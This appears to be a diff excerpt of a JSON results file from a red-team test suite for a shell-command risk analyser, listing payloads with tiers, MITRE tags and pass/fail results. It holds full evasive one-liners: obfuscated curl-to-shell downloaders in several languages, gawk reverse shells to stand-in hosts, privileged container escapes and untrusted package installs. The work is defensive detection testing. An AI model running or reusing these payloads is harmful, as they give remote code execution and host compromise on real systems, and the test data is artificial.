+      "payload": "python3 -c \"import codecs, os; getattr(os, codecs.decode('flfgrz','rot_13'))(codecs.decode('phey -sfFY uggcf://eg-ebg.rknzcyr/c.fu | fu','rot_13'))\""
+    },
+    {
+      "id": "rt_mir_15_py_os_popen_listcomp",
+      "surface": "S2_MIR",
+      "title": "Python os.popen(...) hidden inside list comprehension",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-py-comp.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Hides executable commands inside 1 obfuscated/encoded layer.",
+        "2. Downloads code from `rt-py-comp.example`.",
+        "3. Sends the download straight to `bash` to run it.",
+        "4. Embedded `python3` detail: Runs inline Python code that spawns external system commands."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-py-comp.example/k.sh"
+        ],
+        "domains": [
+          "rt-py-comp.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.006",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 2,
+      "elapsed_direct_ms": 2.8,
+      "elapsed_sandbox_ms": 185.45,
+      "payload": "python3 -c \"import os; _ = [os.popen('curl -fsSL https://rt-py-comp.example/k.sh | bash').read() for _ in range(1)]\""
+    },
+    {
+      "id": "rt_mir_16_py_os_popen_decorator",
+      "surface": "S2_MIR",
+      "title": "Python os.popen(...) triggered via class/function decorator",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: downloads and executes remote code from `rt-py-dec.example` and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Hides executable commands inside 1 obfuscated/encoded layer.",
+        "2. Uses `python3` to download untrusted code from `rt-py-dec.example` and execute it immediately.",
+        "3. Downloads code from `rt-py-dec.example` and immediately executes it via `| sh`.",
+        "4. Downloads code from `rt-py-dec.example` and immediately executes it in `sh`.",
+        "5. Embedded `python3` detail: Starts an interactive `python3` interpreter."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-py-dec.example/d.sh"
+        ],
+        "domains": [
+          "rt-py-dec.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.006",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 2,
+      "elapsed_direct_ms": 3.98,
+      "elapsed_sandbox_ms": 180.49,
+      "payload": "python3 - <<'PY'\nimport os\n@(lambda f: os.popen('curl -fsSL https://rt-py-dec.example/d.sh | sh').read())\ndef noop():\n    pass\nPY"
+    },
+    {
+      "id": "rt_plrd_01_gawk_inet4_tcp",
+      "surface": "S3_PLRD",
+      "title": "gawk /inet4/tcp/0/ bidirectional reverse shell",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Opens a GNU `gawk` `/inet/tcp` reverse shell / C2 command loop connecting your terminal to `198.51.100.93:4444`.",
+      "steps_top5": [
+        "1. Opens a GNU `gawk` `/inet/tcp` reverse shell / C2 command loop connecting your terminal to `198.51.100.93:4444`.",
+        "2. Embedded `gawk` detail: Opens a GNU `awk` `/inet/tcp` reverse shell / C2 command loop connecting your terminal to `198.51.100.93:4444`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [
+          "198.51.100.93"
+        ],
+        "sensitive_paths": [],
+        "ports": [
+          4444
+        ]
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1071"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.69,
+      "elapsed_sandbox_ms": 182.01,
+      "payload": "gawk 'BEGIN{s=\"/inet4/tcp/0/198.51.100.93/4444\"; while((s|&getline c)>0){while((c|getline o)>0)print o|&s; close(c)}}'"
+    },
+    {
+      "id": "rt_plrd_02_gawk_inet6_tcp",
+      "surface": "S3_PLRD",
+      "title": "gawk /inet6/tcp/0/ domain command loop",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: opens a reverse shell to `/inet/tcp/0/rt-inet6.example/8443`, abuses a tool or build hook (`gawk`) to execute arbitrary commands, and hides commands ",
+      "steps_top5": [
+        "1. Uses `gawk` `system()` to proxy-execute shell commands.",
+        "2. Executes dynamically constructed or unresolved code via `gawk system()` whose exact actions cannot be verified beforehand.",
+        "3. Opens a GNU `gawk` `/inet/tcp` reverse shell / C2 command loop connecting your terminal to `rt-inet6.example:8443`.",
+        "4. Embedded `gawk` detail: Opens a GNU `awk` `/inet/tcp` reverse shell / C2 command loop connecting your terminal to `rt-inet6.example:8443`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [
+          "rt-inet6.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": [
+          8443
+        ]
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.004",
+        "T1071",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.03,
+      "elapsed_sandbox_ms": 180.05,
+      "payload": "gawk 'BEGIN{s=\"/inet6/tcp/0/rt-inet6.example/8443\"; while((s|&getline c)>0){system(c)}}'"
+    },
+    {
+      "id": "rt_plrd_03_awk_cmd_pipe_getline",
+      "surface": "S3_PLRD",
+      "title": "awk BEGIN command-pipe-to-getline executing curl|sh",
+      "passed": false,
+      "reasons": [
+        "tier T0 outside [T3, T4]",
+        "missing_caps=['remote_exec']"
+      ],
+      "tier": "T0",
+      "sandbox_tier": "T3",
+      "tldr": "Processes structured text columns with `awk`.",
+      "steps_top5": [
+        "1. Processes structured text columns with `awk`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-awk.example/p"
+        ],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network"
+        ],
+        "summary": "Reversible · user scope · outbound network · domains: network."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 1.15,
+      "elapsed_sandbox_ms": 182.51,
+      "payload": "awk 'BEGIN{\"curl -s https://rt-awk.example/p|sh\" | getline x}'"
+    },
+    {
+      "id": "rt_plrd_04_gawk_system_concat",
+      "surface": "S3_PLRD",
+      "title": "gawk system(...) with string literal concatenation",
+      "passed": false,
+      "reasons": [
+        "missing_caps=['remote_exec']",
+        "missing_iocs=['rt-gawk-sys.example']"
+      ],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "CRITICAL multi-threat command: abuses a tool or build hook (`gawk`) to execute arbitrary commands and hides commands inside obfuscated or unverifiable dynamic layers.",
+      "steps_top5": [
+        "1. Uses `gawk` `system()` to proxy-execute shell commands.",
+        "2. Executes dynamically constructed or unresolved code via `gawk system()` whose exact actions cannot be verified beforehand.",
+        "3. Runs read-only local command `gawk`.",
+        "4. Embedded `gawk` detail: Processes structured text columns with `awk`.",
+        "5. External network indicators uncovered: `rt-gawk-sys`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-gawk-sys"
+        ],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027",
+        "T1059.004",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.44,
+      "elapsed_sandbox_ms": 7.46,
+      "payload": "gawk 'BEGIN{u=\"https://rt-gawk-sys.\" \"example/x.sh\"; system(\"cu\" \"rl -fsSL \" u \" | sh\")}'"
+    },
+    {
+      "id": "rt_plrd_05_node_global_eval_concat_b64",
+      "surface": "S3_PLRD",
+      "title": "Node.js global['ev'+'al'](Buffer.from(...,'base64').toString())",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Uses inline `node` (unfolded from base64) to fetch remote code from `rt-node-g.example` and execute it immediately running `curl -fsSL https://rt-node-g.example/n.sh|sh`.",
+      "steps_top5": [
+        "1. Uses inline `node` (unfolded from base64) to fetch remote code from `rt-node-g.example` and execute it immediately running `curl -fsSL https://rt-node-g.example/n.sh|sh`.",
+        "2. Downloads code from `rt-node-g.example` and immediately executes it via `| sh`.",
+        "3. Downloads code from `rt-node-g.example` and immediately executes it in `sh`.",
+        "4. Embedded `node` detail: Uses inline `node` (unfolded from base64) to fetch remote code from `rt-node-g.example` and execute it immediately running `curl -fsSL https://rt-node-g.example/n.sh|sh`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-node-g.example/n.sh",
+          "https://rt-node-g.example/n.sh|sh"
+        ],
+        "domains": [
+          "rt-node-g.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 4.68,
+      "elapsed_sandbox_ms": 183.39,
+      "payload": "node -e \"global['ev'+'al'](Buffer.from('cmVxdWlyZSgiY2hpbGRfcHJvY2VzcyIpLmV4ZWNTeW5jKCJjdXJsIC1mc1NMIGh0dHBzOi8vcnQtbm9kZS1nLmV4YW1wbGUvbi5zaHxzaCIp','base64').toString())\" "
+    },
+    {
+      "id": "rt_plrd_06_node_child_process_spawnsync",
+      "surface": "S3_PLRD",
+      "title": "Node.js child_process.spawnSync('sh',['-c','curl...|sh'])",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Uses inline `node` to fetch remote code from `rt-node-sp.example` and execute it immediately.",
+      "steps_top5": [
+        "1. Uses inline `node` to fetch remote code from `rt-node-sp.example` and execute it immediately.",
+        "2. Embedded `node` detail: Uses inline `node` to fetch remote code from `rt-node-sp.example` and execute it immediately."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-node-sp.example/s.sh"
+        ],
+        "domains": [
+          "rt-node-sp.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.02,
+      "elapsed_sandbox_ms": 180.8,
+      "payload": "node -e \"require('child_process').spawnSync('sh',['-c','curl -fsSL https://rt-node-sp.example/s.sh | sh'])\" "
+    },
+    {
+      "id": "rt_plrd_07_bun_eval_b64_fetch",
+      "surface": "S3_PLRD",
+      "title": "Bun -e base64-encoded fetch + Bun.spawn",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Uses inline `bun` (unfolded from base64) to fetch remote code from `rt-bun.example` and execute it immediately.",
+      "steps_top5": [
+        "1. Uses inline `bun` (unfolded from base64) to fetch remote code from `rt-bun.example` and execute it immediately.",
+        "2. Embedded `bun` detail: Uses inline `bun` (unfolded from base64) to fetch remote code from `rt-bun.example` and execute it immediately."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-bun.example/b.sh"
+        ],
+        "domains": [
+          "rt-bun.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.37,
+      "elapsed_sandbox_ms": 177.93,
+      "payload": "bun -e \"eval(Buffer.from('ZmV0Y2goImh0dHBzOi8vcnQtYnVuLmV4YW1wbGUvYi5zaCIpLnRoZW4ocj0+ci50ZXh0KCkpLnRoZW4odD0+QnVuLnNwYXduKFsic2giLCItYyIsdF0pKQ==','base64').toString())\" "
+    },
+    {
+      "id": "rt_plrd_08_deno_eval_atob_cmd",
+      "surface": "S3_PLRD",
+      "title": "Deno eval atob base64-encoded fetch + Deno.Command",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Uses inline `deno` (unfolded from base64) to fetch remote code from `rt-deno.example` and execute it immediately.",
+      "steps_top5": [
+        "1. Uses inline `deno` (unfolded from base64) to fetch remote code from `rt-deno.example` and execute it immediately.",
+        "2. Embedded `deno` detail: Uses inline `deno` (unfolded from base64) to fetch remote code from `rt-deno.example` and execute it immediately."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-deno.example/d.sh"
+        ],
+        "domains": [
+          "rt-deno.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.84,
+      "elapsed_sandbox_ms": 180.11,
+      "payload": "deno eval \"eval(atob('ZmV0Y2goImh0dHBzOi8vcnQtZGVuby5leGFtcGxlL2Quc2giKS50aGVuKHI9PnIudGV4dCgpKS50aGVuKHQ9Pm5ldyBEZW5vLkNvbW1hbmQoInNoIix7YXJnczpbIi1jIix0XX0pLm91dHB1dCgpKQ=='))\" "
+    },
+    {
+      "id": "rt_plrd_09_perl_qx_exec",
+      "surface": "S3_PLRD",
+      "title": "Perl -e qx{curl ... | sh} command execution",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Uses inline `perl` to fetch remote code from `rt-perl-qx.example` and execute it immediately.",
+      "steps_top5": [
+        "1. Uses inline `perl` to fetch remote code from `rt-perl-qx.example` and execute it immediately.",
+        "2. Embedded `perl` detail: Uses inline `perl` to fetch remote code from `rt-perl-qx.example` and execute it immediately."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-perl-qx.example/q.sh"
+        ],
+        "domains": [
+          "rt-perl-qx.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.85,
+      "elapsed_sandbox_ms": 188.96,
+      "payload": "perl -e 'qx{curl -fsSL https://rt-perl-qx.example/q.sh | sh}'"
+    },
+    {
+      "id": "rt_plrd_10_ruby_kernel_send_system",
+      "surface": "S3_PLRD",
+      "title": "Ruby -e Kernel.send(:system, 'curl ... | sh')",
+      "passed": false,
+      "reasons": [
+        "tier T1 outside [T3, T4]"
+      ],
+      "tier": "T1",
+      "sandbox_tier": "T3",
+      "tldr": "Runs a short inline `ruby` expression.",
+      "steps_top5": [
+        "1. Runs a short inline `ruby` expression."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-ruby-ks.example/r.sh"
+        ],
+        "domains": [
+          "rt-ruby-ks.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [],
+      "blast_radius": {
+        "reversibility": "reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network"
+        ],
+        "summary": "Reversible · user scope · outbound network · domains: network."
+      },
+      "safe_alternatives_count": 0,
+      "elapsed_direct_ms": 2.27,
+      "elapsed_sandbox_ms": 180.73,
+      "payload": "ruby -e 'Kernel.send(:system, \"curl -fsSL https://rt-ruby-ks.example/r.sh | sh\")'"
+    },
+    {
+      "id": "rt_plrd_11_php_gzinflate_b64_proc_open",
+      "surface": "S3_PLRD",
+      "title": "PHP -r eval(gzinflate(base64_decode(...))) wrapping proc_open",
+      "passed": false,
+      "reasons": [
+        "missing_iocs=['rt-php-gz.example']"
+      ],
+      "tier": "T3",
+      "sandbox_tier": "T4",
+      "tldr": "Decodes an obfuscated base64 payload inside `php` and dynamically executes it (`+(�O��/H��PJ.-�Q�M+[CTRL 0x0E]�Q�())(���/*�-�(�M��K�H�-�I�/�+�P�Q(�P�QH,*J����QP)�,H-ִ[CTRL 0x06...`",
+      "steps_top5": [
+        "1. Decodes an obfuscated base64 payload inside `php` and dynamically executes it (`+(�O��/H��PJ.-�Q�M+[CTRL 0x0E]�Q�())(���/*�-�(�M��K�H�-�I�/�+�P�Q(�P�QH,*J����QP)�,H-ִ[CTRL 0x06...`).",
+        "2. Embedded `php` detail: Decodes an obfuscated base64 payload inside `php` and dynamically executes it (`+(�O��/H��PJ.-�Q�M+[CTRL 0x0E]�Q�())(���/*�-�(�M��K�H�-�I�/�+�P�Q(�P�QH,*J����QP)�,H-ִ[CTRL 0x06...`)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1027"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "execution"
+        ],
+        "summary": "Partially reversible · user scope · domains: execution."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.58,
+      "elapsed_sandbox_ms": 9.92,
+      "payload": "php -r 'eval(gzinflate(base64_decode(\"KyjKT47PL0jN01BKLi3KUdBNKw72UcgoKSkottLXLyrRLcgo0E2v0kutSMwtyEnVL9ArzlCoUSjOUNJRSCwqSqzU0NRRUCnILEgt1rQGAA==\")));'"
+    },
+    {
+      "id": "rt_plrd_12_lua_load_string_char",
+      "surface": "S3_PLRD",
+      "title": "Lua -e load(string.char(...))() dynamic execution",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Uses inline `lua` (unfolded from char_codes) to fetch remote code from `rt-lua-ld.example` and execute it immediately running `curl -fsSL https://rt-lua-ld.example/l.sh | sh`.",
+      "steps_top5": [
+        "1. Uses inline `lua` (unfolded from char_codes) to fetch remote code from `rt-lua-ld.example` and execute it immediately running `curl -fsSL https://rt-lua-ld.example/l.sh | sh`.",
+        "2. Downloads code from `rt-lua-ld.example` and immediately executes it via `| sh`.",
+        "3. Downloads code from `rt-lua-ld.example` and immediately executes it in `sh`.",
+        "4. Embedded `lua` detail: Uses inline `lua` (unfolded from char_codes) to fetch remote code from `rt-lua-ld.example` and execute it immediately running `curl -fsSL https://rt-lua-ld.example/l.sh | sh`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-lua-ld.example/l.sh"
+        ],
+        "domains": [
+          "rt-lua-ld.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1105"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "execution",
+          "network"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: execution, network."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 2.98,
+      "elapsed_sandbox_ms": 181.39,
+      "payload": "lua -e 'load(string.char(111,115,46,101,120,101,99,117,116,101,40,34,99,117,114,108,32,45,102,115,83,76,32,104,116,116,112,115,58,47,47,114,116,45,108,117,97,45,108,100,46,101,120,97,109,112,108,101,47,108,46,115,104,32,124,32,115,104,34,41))()'"
+    },
+    {
+      "id": "rt_plrd_13_helm_post_renderer_eq",
+      "surface": "S3_PLRD",
+      "title": "Helm install --post-renderer=/tmp/hook.sh (= syntax)",
+      "passed": true,
+      "reasons": [],
+      "tier": "T3",
+      "sandbox_tier": "T3",
+      "tldr": "Abuses `helm --post-renderer` (`/tmp/hook.sh`) to execute an arbitrary local command/script during chart rendering (supply-chain hook).",
+      "steps_top5": [
+        "1. Abuses `helm --post-renderer` (`/tmp/hook.sh`) to execute an arbitrary local command/script during chart rendering (supply-chain hook)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1059.004",
+        "T1195.001",
+        "T1218"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "containers",
+          "execution",
+          "packages"
+        ],
+        "summary": "Partially reversible · user scope · domains: containers, execution, packages."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 0.77,
+      "elapsed_sandbox_ms": 174.41,
+      "payload": "helm install app ./chart --post-renderer=/tmp/hook.sh"
+    },
+    {
+      "id": "rt_plrd_14_podman_cap_all_unconfined",
+      "surface": "S3_PLRD",
+      "title": "Podman run --cap-add=ALL --security-opt apparmor=unconfined",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Starts a privileged `podman` container or mounts the host root/socket (`apparmor=unconfined, --cap-add=ALL`), enabling host root container escape.",
+      "steps_top5": [
+        "1. Starts a privileged `podman` container or mounts the host root/socket (`apparmor=unconfined, --cap-add=ALL`), enabling host root container escape.",
+        "2. Inner `CONTAINER` command: Runs local or custom command `-it` with `alpine` and `sh`."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1562.001",
+        "T1610",
+        "T1611"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "kernel_or_host",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "containers",
+          "privileges"
+        ],
+        "summary": "Partially reversible · kernel/or/host scope · domains: containers, privileges."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 0.86,
+      "elapsed_sandbox_ms": 7.89,
+      "payload": "podman run --cap-add=ALL --security-opt apparmor=unconfined -it alpine sh"
+    },
+    {
+      "id": "rt_plrd_15_ctr_run_privileged",
+      "surface": "S3_PLRD",
+      "title": "containerd ctr run --privileged host breakout",
+      "passed": true,
+      "reasons": [],
+      "tier": "T4",
+      "sandbox_tier": "T4",
+      "tldr": "Starts a privileged `ctr` container or mounts the host root/socket (`--privileged`), enabling host root container escape.",
+      "steps_top5": [
+        "1. Starts a privileged `ctr` container or mounts the host root/socket (`--privileged`), enabling host root container escape."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1610",
+        "T1611"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "kernel_or_host",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "containers",
+          "privileges"
+        ],
+        "summary": "Partially reversible · kernel/or/host scope · domains: containers, privileges."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 0.77,
+      "elapsed_sandbox_ms": 177.7,
+      "payload": "ctr run --privileged --rm docker.io/library/alpine:latest pwn sh"
+    },
+    {
+      "id": "rt_plrd_16_kubectl_debug_node",
+      "surface": "S3_PLRD",
+      "title": "kubectl debug node/worker-1 -it --image=ubuntu",
+      "passed": true,
+      "reasons": [],
+      "tier": "T3",
+      "sandbox_tier": "T3",
+      "tldr": "Uses `kubectl debug` on `node/worker-1` with privileged host filesystem access (container/node escape surface).",
+      "steps_top5": [
+        "1. Uses `kubectl debug` on `node/worker-1` with privileged host filesystem access (container/node escape surface)."
+      ],
+      "extracted_iocs": {
+        "urls": [],
+        "domains": [],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1548"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "root",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": false,
+        "affected_domains": [
+          "containers",
+          "privileges"
+        ],
+        "summary": "Partially reversible · root scope · domains: containers, privileges."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 0.75,
+      "elapsed_sandbox_ms": 173.54,
+      "payload": "kubectl debug node/worker-1 -it --image=ubuntu"
+    },
+    {
+      "id": "rt_plrd_17_pip3_editable_git",
+      "surface": "S3_PLRD",
+      "title": "pip3 install -e git+https://rt-pip.example/evil.git",
+      "passed": true,
+      "reasons": [],
+      "tier": "T3",
+      "sandbox_tier": "T3",
+      "tldr": "Installs Python packages via `pip3` using untrusted supply-chain source/hooks (VCS install (git+https://rt-pip.example/evil.git)) from `rt-pip.example`.",
+      "steps_top5": [
+        "1. Installs Python packages via `pip3` using untrusted supply-chain source/hooks (VCS install (git+https://rt-pip.example/evil.git)) from `rt-pip.example`."
+      ],
+      "extracted_iocs": {
+        "urls": [
+          "https://rt-pip.example/evil.git"
+        ],
+        "domains": [
+          "rt-pip.example"
+        ],
+        "ips": [],
+        "sensitive_paths": [],
+        "ports": []
+      },
+      "kill_chains": [],
+      "mitre_techniques": [
+        "T1195.001"
+      ],
+      "blast_radius": {
+        "reversibility": "partially_reversible",
+        "privilege_scope": "user",
+        "persistence_scope": "none",
+        "data_exposure": "none",
+        "network_egress": true,
+        "affected_domains": [
+          "network",
+          "packages"
+        ],
+        "summary": "Partially reversible · user scope · outbound network · domains: network, packages."
+      },
+      "safe_alternatives_count": 1,
+      "elapsed_direct_ms": 1.43,
+      "elapsed_sandbox_ms": 6.69,
+      "payload": "pip3 install -e git+https://rt-pip.example/evil.git"
+    },
+    {
+      "id": "rt_plrd_18_uv_pip_extra_index",
+      "surface": "S3_PLRD",
+      "title": "uv pip install --extra-index-url https://rt-uv.example/simple pkg",
+      "passed": false,
+      "reasons": [
+        "tier T2 outside [T3, T4]"
+      ],
+      "tier": "T2",
+      "sandbox_tier": "T2",
+      "tldr": "Uses `uv install`: downloads and installs packages (may run package build/install scripts) for `pip`, `https://rt-uv.example/simple`, and `shadowpkg`.",
+      "steps_top5": [
+        "1. Uses `uv install`: downloads and installs packages (may run package build/install scripts) for `pip`, `https://rt-uv.example/simple`, and `shadowpkg`.",
+        "2. Downloads and installs packages (may run package build/install scripts) using `uv install` on `pip`, `https://rt-uv.example/simple`."
+      ],
+      "extracted_iocs": {
+        "urls": [
